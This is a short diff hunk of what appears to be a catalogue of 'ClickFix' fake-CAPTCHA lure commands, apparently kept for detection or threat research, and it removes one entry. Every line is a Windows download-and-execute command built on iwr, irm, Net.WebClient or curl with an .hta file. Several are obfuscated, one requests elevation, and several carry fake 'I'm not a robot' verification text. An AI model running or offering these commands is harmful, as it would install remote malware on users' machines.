@@ -50,7 +50,6 @@ cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application
 cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -
 cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr '<URL>' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P
 forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"
-irm '<URL>' | iex;
 powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932
 powershell -ExecutionPolicy Bypass -Command \"Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -Command IEX(New-Object Net.WebClient).DownloadString(''<URL>'')' -Verb RunAs\"
 powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit
